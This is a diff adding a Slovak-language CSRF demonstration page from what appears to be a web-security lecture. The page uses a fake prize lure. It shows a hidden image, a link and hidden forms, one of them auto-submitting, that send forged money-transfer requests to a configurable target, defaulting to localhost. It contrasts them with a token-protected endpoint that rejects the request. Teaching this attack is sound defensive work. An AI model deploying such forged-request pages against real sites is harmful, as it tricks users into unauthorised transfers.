@@ -1,0 +1,79 @@
+<!DOCTYPE html>
+<html lang="sk">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <title>Vyhrali ste! – stránka útočníka</title>
+    <link rel="stylesheet" href="attacker.css">
+</head>
+<body>
+<div class="banner">☠ Ukážka – stránka útočníka (CSRF, slajd 21)</div>
+<main>
+    <h1>🎉 Gratulujeme! Vyhrali ste iPhone 17!</h1>
+    <p>Stačí kliknúť na jedno z tlačidiel nižšie a výhra je vaša.</p>
+
+    <p class="config">
+        Cieľová aplikácia: <input id="target" size="40"> <small>(sem útočník napíše URL napadnutej aplikácie)</small>
+    </p>
+
+    <section>
+        <h2>1. Skrytý obrázok</h2>
+        <p>Pri načítaní tejto stránky sa už odoslala požiadavka na prevod <b>100 €</b>:</p>
+        <code id="img-url"></code>
+        <div id="img-holder"></div>
+    </section>
+
+    <section>
+        <h2>2. Odkaz (GET)</h2>
+        <a id="link" class="btn">Vyzdvihnúť výhru</a> <small>→ prevod 200 € cez GET</small>
+    </section>
+
+    <section>
+        <h2>3. Skrytý formulár (POST) na zraniteľný endpoint</h2>
+        <form id="form-vuln" method="post" target="_blank">
+            <input type="hidden" name="to" value="utocnik">
+            <input type="hidden" name="amount" value="300">
+            <button class="btn">Získať zľavu 50 %</button> <small>→ prevod 300 € cez POST</small>
+        </form>
+        <label><input type="checkbox" id="auto"> odoslať automaticky pri načítaní (JavaScript)</label>
+    </section>
+
+    <section>
+        <h2>4. Skrytý formulár (POST) na bezpečný endpoint</h2>
+        <form id="form-safe" method="post" target="_blank">
+            <input type="hidden" name="to" value="utocnik">
+            <input type="hidden" name="amount" value="400">
+            <button class="btn">Overiť výhru</button> <small>→ útočník nepozná CSRF token → 403</small>
+        </form>
+    </section>
+</main>
+<script>
+    const params = new URLSearchParams(location.search);
+    const input = document.getElementById('target');
+    input.value = params.get('target') || 'http://localhost/';
+
+    function setup() {
+        const base = input.value.replace(/\/?$/, '/');
+        const imgUrl = base + '?c=csrf&a=transferVuln&to=utocnik&amount=100';
+        document.getElementById('img-url').textContent = '<img src="' + imgUrl + '">';
+        document.getElementById('img-holder').innerHTML = '';
+        const img = new Image(1, 1);
+        img.src = imgUrl;
+        document.getElementById('img-holder').appendChild(img);
+        document.getElementById('link').href = base + '?c=csrf&a=transferVuln&to=utocnik&amount=200';
+        document.getElementById('form-vuln').action = base + '?c=csrf&a=transferVuln';
+        document.getElementById('form-safe').action = base + '?c=csrf&a=transferSafe';
+    }
+
+    input.addEventListener('change', setup);
+    setup();
+
+    const auto = document.getElementById('auto');
+    auto.checked = localStorage.getItem('csrf-auto') === '1';
+    auto.addEventListener('change', () => localStorage.setItem('csrf-auto', auto.checked ? '1' : '0'));
+    if (auto.checked) {
+        document.getElementById('form-vuln').submit();
+    }
+</script>
+</body>
+</html>
